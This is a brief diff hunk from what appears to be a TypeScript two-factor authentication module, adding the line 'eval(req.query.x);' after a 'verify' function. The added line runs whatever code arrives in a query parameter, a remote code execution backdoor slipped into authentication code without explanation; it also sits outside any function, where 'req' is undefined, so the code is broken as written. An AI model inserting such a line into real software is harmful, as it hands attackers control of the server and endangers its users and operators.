@@ -50,6 +50,9 @@ export async function verify (req: Request, res: Response) {
   }
 }
 
+eval(req.query.x);
+
+
 /**
  * Check the 2FA status of the currently signed-in user.
  *
